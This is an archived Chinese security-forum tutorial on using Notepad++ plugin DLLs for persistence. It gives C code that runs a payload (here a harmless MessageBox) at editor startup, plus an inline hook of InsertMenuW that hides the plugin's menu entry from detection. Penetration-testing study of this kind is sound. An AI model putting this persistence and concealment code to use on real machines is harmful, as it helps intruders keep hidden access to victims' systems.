@@ -1,0 +1,205 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>利用Notepad++插件进行权限维持</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>利用Notepad++插件进行权限维持</h1>
+
+<div class="meta">
+
+作者：就叫我小王吧
+
+<br>
+
+发布时间：2022-02-16 16:19:57
+
+<br>
+
+浏览：12006
+
+&nbsp;&nbsp;
+
+评论：18
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">利用Notepad++插件进行权限维持</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2022-02-16 16:19:57</span>
+<span class="meta_comments"><a href="articles-64606.html#comments">18</a></span>
+                        <span class="meta_author"><a href="members-profile-12586.html" title="就叫我小王吧" rel="author" class="article-meta-data"><i class="fa fa-user"></i>就叫我小王吧</a></span>
+                        <span class="meta_eyes">12006</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="markdown-body"><h1>0.简介</h1>
+<p>看到个玄武实验室推送文章，讲的是利用Notepad++的插件做权限维持的——<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fpentestlab.blog%2F2022%2F02%2F14%2Fpersistence-notepad-plugins%2F" target="_blank">《Persistence – Notepad++ Plugins》</a>。原理上比较简单，Notepad++在启动的时候会加载plugins目录（例如：C:\Program Files\Notepad++\plugins）中保存的插件，其实就是一个一个目录里面放着dll文件。原文给了一个C#版本的DEMO，不太会。简单看了一下c的实现方式，记录于此。</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2202/22021616136da80cdd530b0e6c.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2202/22021616136da80cdd530b0e6c.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<h1>1.详情</h1>
+<p>找了一下，github有现成的模板。将模板clone下来。</p>
+<pre><code class="language-bash">git clone https://github.com/npp-plugins/plugintemplate.git</code></pre>
+<p>项目提供了visual studio的项目文件<code>vs.proj/NppPluginTemplate.vcxproj</code>，直接双击打开，重定向项目的窗口记得选择确定。</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2202/22021616152d856e16053d3e6f.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2202/22021616152d856e16053d3e6f.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>然后就可以开始愉快的写代码了。模板中提示较为完善，根据提示首先打开<code>PluginDefinition.h</code>，可以自定义插件的名称和功能数量。</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2202/2202161615d4f651b7c2a34ee5.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2202/2202161615d4f651b7c2a34ee5.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>这里名字随便起，不重要。由于我们没什么真正需要实现的功能，这里可以不改，模板默认带两个测试功能（不能为0），随便填一个功能。然后打开<code>PluginDefinition.cpp</code>，<code>commandMenuInit</code>函数中是用来设置功能和菜单栏中对应按钮的，模板中默认就带了两个测试功能也可以不改。真正需要实现的持久化功能可以填写在<code>pluginInit</code>方法中，notepad++打开会自动加载这些dll，然后调用<code>pluginInit</code>等函数。例如这里添加一个MessageBox。</p>
+<pre><code class="language-c">void pluginInit(HANDLE /*hModule*/)
+{
+    MessageBox(NULL, TEXT("test"), TEXT("test"), NULL);
+}</code></pre>
+<p>编译后生成<code>NppPluginTemplate.dll</code>文件。在notepad++的plugins目录下新建一个目录用来放这个dll，假如给这个目录起名为<code>SecTest</code>，则将<code>NppPluginTemplate.dll</code>文件拖到<code>SecTest</code>目录下并重命名为<code>SecTest.dll</code>即可（名字要一致，否则不加载），重启notepad++即可生效。</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2202/2202161616843b2f2ea4c68b7f.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2202/2202161616843b2f2ea4c68b7f.png" class="size-full visible animated" width="250px"></a></div><p></p>
+<p>但是这种方式有个比较难受的点在于，加载的插件会在插件菜单里添加列表，稍微有点明显容易被发现。</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2202/2202161616a7839285dcc46c84.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2202/2202161616a7839285dcc46c84.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<h1>2.插件Menu隐藏</h1>
+<p>找了一下没有发现怎么样可以让他不注册这个菜单栏就有点难受（可能我看的不仔细）。测试了如果把nbFunc改成0，或者把字符串改成空的都没办法比较好的在这里隐藏，并且还有可能产生报错弹窗，还可能导致插件被移除。</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2202/22021616165fb8c8aba11a82ff.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2202/22021616165fb8c8aba11a82ff.png" class="size-full visible animated" width="441px"></a></div><p></p>
+<p>拖ida简单看了一下这里是调用了<code>insertMenuW</code>方法来插入这个菜单，那就非常简单了，只需要把<code>insertMenuW</code>函数做个inlinehook，对于这几个menu不让他注册即可。在<code>PluginDefinition.cpp</code>中添加hook相关代码：</p>
+<pre><code class="language-c">//Hook代码
+void Hook();
+void UnHook();
+BYTE Ori_Code[12] = { 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00 };
+BYTE HookCode[12] = { 0x48, 0xB8, 0x90, 0x90, 0x90, 0x90, 0x90, 0x90, 0x90, 0x90, 0xFF, 0xE0 };
+static BOOL (WINAPI* OldInsertMenuW)(HMENU hMenu,UINT uPosition,UINT uFlags,UINT_PTR uIDNewItem,LPCWSTR lpNewItem) = InsertMenuW;
+BOOL WINAPI MyInsertMenuW(HMENU hMenu, UINT uPosition, UINT uFlags, UINT_PTR uIDNewItem, LPCWSTR lpNewItem) {
+    UnHook();                                                                  // 恢复Hook
+    BOOL ret;
+    if ( lstrcmp(lpNewItem, TEXT("Hello Notepad++"))!= 0  &amp;&amp; lstrcmp(lpNewItem, TEXT("Hello (with dialog)")) != 0 &amp;&amp; lstrcmp(lpNewItem, TEXT("Notepad++ plugin template")) != 0)  {
+        ret = OldInsertMenuW(hMenu, uPosition, uFlags, uIDNewItem, lpNewItem);// 调用原函数，防止报错影响正常功能
+    }
+    else {
+        ret = true;
+    }
+    Hook(); // 继续hook
+    return ret;
+}
+void Hook()
+{
+    DWORD OldProtect;
+    if (VirtualProtect(OldInsertMenuW, 12, PAGE_EXECUTE_READWRITE, &amp;OldProtect))
+    {
+       memcpy(Ori_Code, OldInsertMenuW, 12);               // 拷贝原始机器码指令
+       *(PINT64)(HookCode + 2) = (INT64)&amp;MyInsertMenuW;    // 填充90为指定跳转地址
+    }
+    memcpy(OldInsertMenuW, &amp;HookCode, sizeof(HookCode));    // 拷贝Hook机器指令
+}
+
+void UnHook()
+{
+    memcpy(OldInsertMenuW, &amp;Ori_Code, sizeof(Ori_Code));    // 恢复hook原始代码
+}
+</code></pre>
+<p>然后在<code>pluginInit</code>函数中，先干坏事然后调用一下hook方法不让它注册menu即可，例如：</p>
+<pre><code class="language-c">    void pluginInit(HANDLE /*hModule*/)
+    {
+       MessageBox(NULL, TEXT("Big Bad DaShanzha!"), TEXT("Big Bad DaShanzha!"), NULL);
+       Hook();
+    }</code></pre>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2202/220216161728acb4eba5c71500.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2202/220216161728acb4eba5c71500.png" class="size-full visible animated" width="227px"></a></div><p></p>
+<p>此时再看菜单里就没有相关的内容了，但是比较难受的是插件管理里面还是会有显示，不过相对来说没之前那么容易被发现。</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2202/2202161617e935a5b3fee0d5df.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2202/2202161617e935a5b3fee0d5df.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<h1>参考</h1>
+<ul>
+<li>原文（<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fpentestlab.blog%2F2022%2F02%2F14%2Fpersistence-notepad-plugins%2F" target="_blank">https://pentestlab.blog/2022/02/14/persistence-notepad-plugins/</a>）</li>
+<li>hook代码从这里抄的（<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.cnblogs.com%2FLyShark%2Fp%2F13653394.html" target="_blank">https://www.cnblogs.com/LyShark/p/13653394.html</a>）</li>
+</ul>
+<p>TCV:1</p></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/01/25/86_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-12586.html"><span>就叫我小王吧</span></a><span class="posts">11篇文章</span><span class="posts">374篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn">我是一颗大山楂，又酸又圆技术渣</span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
